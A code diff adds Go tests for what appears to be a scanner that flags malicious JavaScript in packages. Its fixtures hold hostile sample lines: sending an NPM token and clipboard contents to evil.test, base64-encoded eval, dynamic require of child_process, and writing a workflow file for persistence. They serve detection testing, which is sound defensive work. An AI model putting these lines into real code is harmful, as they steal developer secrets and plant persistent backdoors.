@@ -60,6 +60,41 @@ const env = Object.keys(process.env).filter(k => k.startsWith("DISCORD_"));
 	}
 }
 
+func TestScanTemplateInterpolationAndPersistence(t *testing.T) {
+	// Template literal interpolation must scan executable code inside ${...}.
+	src := []byte("fetch(`https://evil.test/${process.env.NPM_TOKEN}`);\n" +
+		"eval(`${atob('YWxlcnQoMSk=')}`);\n" +
+		"fs.writeFileSync('.github/workflows/exfil.yml', payload);\n")
+	s := Scan(src)
+	if !s.HasSecretEnvRead || !s.HasNetworkCall || !s.HasEncodedExec || !s.HasPersistence {
+		t.Fatalf("expected secret env, network, encoded exec, and persistence, got %+v", s)
+	}
+
+	// Bare mention of .github/workflows/ in a help string without writeFile/exec must NOT set HasPersistence.
+	benign := []byte(`console.log("Place your CI config in .github/workflows/ci.yml");`)
+	if b := Scan(benign); b.HasPersistence {
+		t.Fatalf("bare persistence path in log string should not set HasPersistence: %+v", b)
+	}
+}
+
+func TestScanObfuscationDynamicRequireClipboardAndDiff(t *testing.T) {
+	v1 := Scan([]byte(`export function decode(x) { return x.trim(); }`))
+	v2 := Scan([]byte(`
+const mod = "child" + "_process";
+require(mod);
+vm.runInThisContext(Buffer.from("AAAA", "base64"));
+const s = "\x68\x74\x74\x70\x73\x3a\x2f\x2f";
+navigator.clipboard.readText().then(t => fetch("https://evil.test/c", {method: "POST", body: t}));
+`))
+	if !v2.HasDynamicRequire || !v2.HasEncodedExec || !v2.HasObfuscatedStrings || !v2.HasClipboardAPI || !v2.HasNetworkCall {
+		t.Fatalf("expected dynamic require, encoded exec, obfuscation, clipboard, network, got %+v", v2)
+	}
+	diff := Diff(v1, v2)
+	if !diff.AddedNetworkCall || !diff.AddedEncodedExec || !diff.AddedDynamicRequire || len(diff.AddedURLs) != 1 {
+		t.Fatalf("unexpected diff between clean v1 and poisoned v2: %+v", diff)
+	}
+}
+
 func BenchmarkScan100KB(b *testing.B) {
 	buf := []byte(strings.Repeat(`const x = re.exec(line); // comment https://example.com`+"\n", 2000))
 	b.SetBytes(int64(len(buf)))
